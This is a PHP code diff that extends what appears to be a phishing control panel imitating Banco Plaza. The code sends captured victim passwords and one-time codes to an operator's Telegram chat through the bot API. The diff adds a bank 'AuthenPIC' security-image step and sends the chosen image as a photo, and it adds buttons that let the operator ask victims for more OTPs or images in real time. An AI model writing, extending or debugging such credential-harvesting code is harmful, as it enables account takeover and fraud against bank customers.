@@ -20,6 +20,16 @@ define('SESSIONS_FILE', DATA_DIR . '/sessions.json');
 define('SESSIONS_LOCK_FILE', DATA_DIR . '/sessions.lock');
 define('TELEGRAM_LOG_FILE', DATA_DIR . '/telegram_errors.log');
 
+define('AUTHENPIC_DIR', __DIR__ . '/assets/authenpic');
+define('AUTHENPIC_CATALOG', [
+    'pic_1' => ['label' => 'Ancla',    'file' => AUTHENPIC_DIR . '/pic_1.jpg'],
+    'pic_2' => ['label' => 'Brújula',  'file' => AUTHENPIC_DIR . '/pic_2.jpg'],
+    'pic_3' => ['label' => 'Llave',    'file' => AUTHENPIC_DIR . '/pic_3.jpg'],
+    'pic_4' => ['label' => 'Escudo',   'file' => AUTHENPIC_DIR . '/pic_4.jpg'],
+    'pic_5' => ['label' => 'Estrella', 'file' => AUTHENPIC_DIR . '/pic_5.jpg'],
+    'pic_6' => ['label' => 'Reloj',    'file' => AUTHENPIC_DIR . '/pic_6.jpg'],
+]);
+
 if (!is_dir(DATA_DIR)) {
     @mkdir(DATA_DIR, 0775, true);
 }
@@ -82,6 +92,10 @@ function format_presence_badge(array $session): string {
 
 function build_session_telegram_text(array $session, string $extraLine = ''): string {
     $esc = static fn($v) => htmlspecialchars((string) $v, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8');
+    $picLabel = (string) ($session['authenpic_label'] ?? '');
+    $picKey   = (string) ($session['authenpic_key'] ?? '');
+    $picText  = $picKey !== '' ? ($picLabel !== '' ? "{$picLabel} ({$picKey})" : $picKey) : '';
+
     $lines = [
         '🎛️ <b>Panel de control Banco Plaza</b>',
         '📡 Estado: <b>' . $esc(format_presence_badge($session)) . '</b>',
@@ -90,6 +104,7 @@ function build_session_telegram_text(array $session, string $extraLine = ''): st
         '🔑 Contraseña: <code>' . $esc($session['password'] ?? '') . '</code>',
         '🎯 Método: <b>' . $esc(strtoupper((string) ($session['method'] ?? 'email'))) . '</b>',
         '🔢 Último OTP: <code>' . $esc($session['otp'] ?? '') . '</code>',
+        '🖼️ AuthenPIC: <code>' . $esc($picText) . '</code>',
     ];
     if ($extraLine !== '') {
         $lines[] = $extraLine;
@@ -99,18 +114,29 @@ function build_session_telegram_text(array $session, string $extraLine = ''): st
 
 function telegram_request(string $method, array $payload): array {
     $url = 'https://api.telegram.org/bot' . TELEGRAM_BOT_TOKEN . '/' . $method;
-    $jsonBody = json_encode($payload, JSON_UNESCAPED_UNICODE);
+    $isMultipart = false;
+    foreach ($payload as $val) {
+        if ($val instanceof CURLFile) {
+            $isMultipart = true;
+            break;
+        }
+    }
 
     if (function_exists('curl_init')) {
         $ch = curl_init($url);
-        curl_setopt_array($ch, [
+        $opts = [
             CURLOPT_POST => true,
-            CURLOPT_POSTFIELDS => $jsonBody,
-            CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
             CURLOPT_RETURNTRANSFER => true,
             CURLOPT_CONNECTTIMEOUT => 6,
-            CURLOPT_TIMEOUT => 12,
-        ]);
+            CURLOPT_TIMEOUT => 15,
+        ];
+        if ($isMultipart) {
+            $opts[CURLOPT_POSTFIELDS] = $payload;
+        } else {
+            $opts[CURLOPT_POSTFIELDS] = json_encode($payload, JSON_UNESCAPED_UNICODE);
+            $opts[CURLOPT_HTTPHEADER] = ['Content-Type: application/json'];
+        }
+        curl_setopt_array($ch, $opts);
         $response = curl_exec($ch);
         $error = curl_error($ch);
         $code = (int) curl_getinfo($ch, CURLINFO_HTTP_CODE);
@@ -128,6 +154,11 @@ function telegram_request(string $method, array $payload): array {
         log_telegram_error($method . ' curl error: ' . ($error ?: 'respuesta vacía'));
     }
 
+    if ($isMultipart) {
+        return ['ok' => false, 'error' => 'cURL es requerido para sendPhoto'];
+    }
+
+    $jsonBody = json_encode($payload, JSON_UNESCAPED_UNICODE);
     $ctx = stream_context_create([
         'http' => [
             'method' => 'POST',
@@ -153,12 +184,32 @@ function telegram_request(string $method, array $payload): array {
     return $decoded;
 }
 
+function send_authenpic_photo_to_telegram(array $session, string $picKey, string $caption): void {
+    $info = AUTHENPIC_CATALOG[$picKey] ?? null;
+    if ($info === null || !is_file($info['file'])) {
+        telegram_request('sendMessage', [
+            'chat_id' => TELEGRAM_CHAT_ID,
+            'text' => $caption . "\n⚠️ Archivo local no encontrado para {$picKey}",
+            'parse_mode' => 'HTML',
+        ]);
+        return;
+    }
+
+    telegram_request('sendPhoto', [
+        'chat_id' => TELEGRAM_CHAT_ID,
+        'photo' => new CURLFile($info['file']),
+        'caption' => $caption,
+        'parse_mode' => 'HTML',
+    ]);
+}
+
 function sync_single_session_message(string $sessionId, array &$session, string $text): void {
     $keyboard = [
         'inline_keyboard' => [
             [
                 ['text' => '❌ Error login', 'callback_data' => 'action:error_login:' . $sessionId],
                 ['text' => '📲 Pedir OTP', 'callback_data' => 'action:pedir_otp:' . $sessionId],
+                ['text' => '🖼️ Pedir IMG', 'callback_data' => 'action:pedir_img:' . $sessionId],
             ],
         ],
     ];
